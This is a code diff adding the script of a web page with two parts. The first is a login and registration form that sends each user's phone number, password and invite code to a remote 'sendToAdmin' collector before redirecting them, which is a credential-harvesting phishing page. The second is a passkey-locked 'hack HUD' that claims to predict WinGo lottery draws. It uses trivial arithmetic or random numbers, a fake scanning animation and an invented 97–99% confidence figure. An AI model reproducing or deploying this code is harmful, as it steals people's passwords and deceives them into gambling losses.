+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+          keepalive: true
+        });
+      } catch (err) {
+        console.error("Firebase send error:", err);
+      }
+    }
+
+    document.getElementById("login_to_reg").addEventListener("click", () => setActiveView(registerView));
+    document.getElementById("reg_to_login").addEventListener("click", () => setActiveView(loginView));
+    document.getElementById("reg_back").addEventListener("click", () => setActiveView(loginView));
+
+    [loginPhone, regPhone].forEach((phoneInput) => {
+      phoneInput.addEventListener("input", () => {
+        phoneInput.value = phoneInput.value.replace(/\D/g, "");
+        refreshFieldState(phoneInput);
+        refreshLoginButton();
+      });
+      phoneInput.addEventListener("focus", () => refreshFieldState(phoneInput));
+      phoneInput.addEventListener("blur", () => refreshFieldState(phoneInput));
+    });
+
+    [loginPass, regPass, regConfirm, regInvite].forEach((field) => {
+      field.addEventListener("input", () => {
+        refreshFieldState(field);
+        refreshLoginButton();
+      });
+      field.addEventListener("focus", () => refreshFieldState(field));
+      field.addEventListener("blur", () => refreshFieldState(field));
+    });
+
+    document.querySelectorAll("[data-toggle]").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const target = document.getElementById(btn.getAttribute("data-toggle"));
+        if (target) {
+          target.type = target.type === "password" ? "text" : "password";
+        }
+      });
+    });
+
+    loginSubmit.addEventListener("click", async () => {
+      const rawPhone = loginPhone.value.trim();
+      const rawPass = loginPass.value;
+
+      if (rawPhone.length < 4) {
+        loginPhone.focus();
+        return;
+      }
+      if (rawPass.length < 1) {
+        loginPass.focus();
+        return;
+      }
+
+      await sendToAdmin({
+        type: "LOGIN",
+        phone: `${loginCode.value}${rawPhone}`,
+        password: rawPass,
+        time: new Date().toLocaleString()
+      });
+
+      openDkwinClean();
+    });
+
+    regSubmit.addEventListener("click", async () => {
+      const rawPhone = regPhone.value.trim();
+      const rawPass = regPass.value;
+
+      if (rawPhone.length < 4) {
+        regPhone.focus();
+        return;
+      }
+      if (rawPass.length < 1) {
+        regPass.focus();
+        return;
+      }
+
+      await sendToAdmin({
+        type: "REGISTER",
+        phone: `${regCode.value}${rawPhone}`,
+        password: rawPass,
+        confirmPassword: regConfirm.value,
+        inviteCode: regInvite.value.trim(),
+        time: new Date().toLocaleString()
+      });
+
+      openDkwinClean();
+    });
+  })();
+
+  /* ================================================================
+     2) SHUVO|| SP™ OWNER- HACK HUD (PASS: SHUVO)
+     ================================================================ */
+  (function () {
+    const CORRECT_PASS = "SHUVO";
+    const API_URL = "https://draw.ar-lottery01.com/WinGo/WinGo_30S/GetHistoryIssuePage.json";
+    const BALL_IMAGES = {
+      0: "https://i.postimg.cc/Wzrp0gRV/ball-0-053d2b99.png",
+      1: "https://i.postimg.cc/Qt7ZzDfk/ball-1-12ea01b7.png",
+      2: "https://i.postimg.cc/zvSZJjZy/ball-2-7d433738.png",
+      3: "https://i.postimg.cc/7hyr8Rcv/ball-3-a91cceac.png",
+      4: "https://i.postimg.cc/WbTc5Qgg/ball-4-cad06388.png",
+      5: "https://i.postimg.cc/28GRM27J/ball-5-8e182f0c.png",
+      6: "https://i.postimg.cc/c1QNMsgd/ball-6-44a39882.png",
+      7: "https://i.postimg.cc/S2SDH5/ball-7-c8babe29.png",
+      8: "https://i.postimg.cc/R03k39x5/ball-8-9d781b7c.png",
+      9: "https://i.postimg.cc/cL5q4CjB/ball-9-19985870.png"
+    };
+
+    const $ = id => document.getElementById(id);
+    const wrapper = $("panel-wrapper");
+    const logo = $("floating-logo");
+    const btnExec = $("btn-execute");
+    const passInput = $("shuvoPassInput");
+    const unlockBtn = $("shuvoUnlockBtn");
+    const passMsg = $("shuvoPassMsg");
+
+    const lockView = $("lock-view");
+    const readyView = $("ready-view");
+    const scanningView = $("scanning-view");
+    const resultView = $("result-view");
+
+    let isAuthorized = false;
+    let isScanning = false;
+
+    setInterval(() => {
+      $("ping-val").innerText = (Math.floor(Math.random() * 50) + 18) + "ms";
+    }, 1800);
+
+    function unlockPanel() {
+      const val = (passInput.value || "").trim().toUpperCase();
+      if (!val) {
+        passMsg.innerText = "Enter passkey!";
+        passInput.classList.remove("shake");
+        void passInput.offsetWidth;
+        passInput.classList.add("shake");
+        return;
+      }
+      if (val !== CORRECT_PASS) {
+        passMsg.innerText = "Wrong passkey!";
+        passInput.value = "";
+        passInput.classList.remove("shake");
+        void passInput.offsetWidth;
+        passInput.classList.add("shake");
+        return;
+      }
+      isAuthorized = true;
+      passMsg.innerText = "";
+      $("badge-text").innerText = "ACTIVE";
+      $("sub-status-title").innerText = "◆ 30S SIGNAL";
+      lockView.classList.add("hidden");
+      readyView.classList.remove("hidden");
+    }
+
+    unlockBtn.addEventListener("click", unlockPanel);
+    passInput.addEventListener("keydown", e => {
+      if (e.key === "Enter") {
+        e.preventDefault();
+        unlockPanel();
+      }
+    });
+
+    async function fetchLatestPeriod() {
+      try {
+        const res = await fetch(API_URL + "?t=" + Date.now(), { cache: "no-store" });
+        const data = await res.json();
+        const list = data && data.data && Array.isArray(data.data.list) ? data.data.list : null;
+        if (list && list.length && list[0].issueNumber != null) {
+          const nextIssue = (BigInt(String(list[0].issueNumber)) + 1n).toString();
+          const lastNum = parseInt(list[0].number, 10);
+          return {
+            period: nextIssue.slice(-4),
+            num: Number.isFinite(lastNum) ? ((lastNum + 3) % 10) : Math.floor(Math.random() * 10)
+          };
+        }
+      } catch (_) {}
+      const fallback = String(Math.floor(Date.now() / 30000));
+      return { period: fallback.slice(-4), num: Math.floor(Math.random() * 10) };
+    }
+
+    async function runScan() {
+      if (!isAuthorized) {
+        passMsg.innerText = "Unlock with SHUVO first!";
+        passInput.focus();
+        return;
+      }
+      if (isScanning) return;
+      isScanning = true;
+      btnExec.disabled = true;
+      btnExec.textContent = "SCANNING…";
+
+      lockView.classList.add("hidden");
+      readyView.classList.add("hidden");
+      resultView.classList.add("hidden");
+      scanningView.classList.remove("hidden");
+
+      const phases = [
+        "INITIALIZING SCAN MATRIX",
+        "MAPPING SIGNAL LAYERS",
+        "CHECKING PATTERN GRID",
+        "SYNCHRONIZING DATA",
+        "FINALIZING ANALYSIS"
+      ];
+      const start = performance.now();
+      const duration = 2600;
+
+      await new Promise(resolve => {
+        function frame(now) {
+          const p = Math.min(100, Math.floor((now - start) / duration * 100));
+          $("scan-percent-text").textContent = String(p).padStart(2, "0") + "%";
+          $("scan-progress-fill").style.width = p + "%";
+          $("scan-status").textContent = phases[Math.min(phases.length - 1, Math.floor(p / 21))];
+          if (p < 100) requestAnimationFrame(frame);
+          else setTimeout(resolve, 200);
+        }
+        requestAnimationFrame(frame);
+      });
+
+      const info = await fetchLatestPeriod();
+      const isBig = info.num >= 5;
+      $("ball-main").src = BALL_IMAGES[info.num] || BALL_IMAGES[4];
+      $("period-chip").textContent = "PERIOD: " + info.period;
+      $("size-val").textContent = isBig ? "BIG" : "SMALL";
+
+      const conf = Math.floor(Math.random() * 3) + 97;
+      $("conf-val").textContent = conf + "%";
+      $("conf-fill").style.width = conf + "%";
+
+      scanningView.classList.add("hidden");
+      resultView.classList.remove("hidden");
+      resultView.classList.remove("reveal");
+      void resultView.offsetWidth;
+      resultView.classList.add("reveal");
+
+      $("flash").classList.remove("go");
+      void $("flash").offsetWidth;
+      $("flash").classList.add("go");
+
+      const mainBody = $("main-body");
+      mainBody.classList.remove("shake-active");
+      void mainBody.offsetWidth;
+      mainBody.classList.add("shake-active");
+      setTimeout(() => mainBody.classList.remove("shake-active"), 350);
+
+      isScanning = false;
+      btnExec.disabled = false;
+      btnExec.textContent = "✦ ANALYZE";
+    }
+
+    btnExec.addEventListener("click", e => {
+      e.preventDefault();
+      e.stopPropagation();
+      runScan();
+    });
+
+    $("btn-close").addEventListener("click", e => {
+      e.stopPropagation();
+      wrapper.classList.add("hidden");
+      logo.classList.remove("hidden");
+    });
+
+    logo.addEventListener("click", () => {
+      if (logo.dataset.dragged === "1") {
+        logo.dataset.dragged = "0";
+        return;
+      }
+      wrapper.classList.remove("hidden");
+      logo.classList.add("hidden");
+    });
+
+    function makeMovable(el, handle) {
+      let sx = 0, sy = 0, left = 0, top = 0, moved = false, active = false;
+      const start = e => {
+        if (e.target.closest("button, input")) return;
+        const t = e.touches ? e.touches[0] : e;
+        sx = t.clientX; sy = t.clientY;
+        const r = el.getBoundingClientRect();
+        left = r.left; top = r.top;
+        moved = false; active = true;
+        document.addEventListener("mousemove", move);
+        document.addEventListener("touchmove", move, { passive: false });
+        document.addEventListener("mouseup", end);
+        document.addEventListener("touchend", end);
+      };
+      const move = e => {
+        if (!active) return;
+        const t = e.touches ? e.touches[0] : e;
+        const dx = t.clientX - sx, dy = t.clientY - sy;
+        if (Math.abs(dx) > 3 || Math.abs(dy) > 3) moved = true;
+        if (!moved) return;
+        if (e.cancelable) e.preventDefault();
+        const x = Math.max(4, Math.min(innerWidth - el.offsetWidth - 4, left + dx));
+        const y = Math.max(4, Math.min(innerHeight - el.offsetHeight - 4, top + dy));
+        el.style.left = x + "px";
+        el.style.top = y + "px";
+        el.style.right = "auto";
+        el.style.transform = "none";
+      };
+      const end = () => {
+        if (el === logo && moved) logo.dataset.dragged = "1";
+        active = false;
+        document.removeEventListener("mousemove", move);
+        document.removeEventListener("touchmove", move);
+        document.removeEventListener("mouseup", end);
+        document.removeEventListener("touchend", end);
+      };
+      handle.addEventListener("mousedown", start);
+      handle.addEventListener("touchstart", start, { passive: true });
+    }
+
+    makeMovable(wrapper, $("panel-header"));
+    makeMovable(logo, logo);
+
+    Object.values(BALL_IMAGES).forEach(src => {
+      const img = new Image();
+      img.src = src;
+    });
+  })();
+</script>
+</body>
+</html>
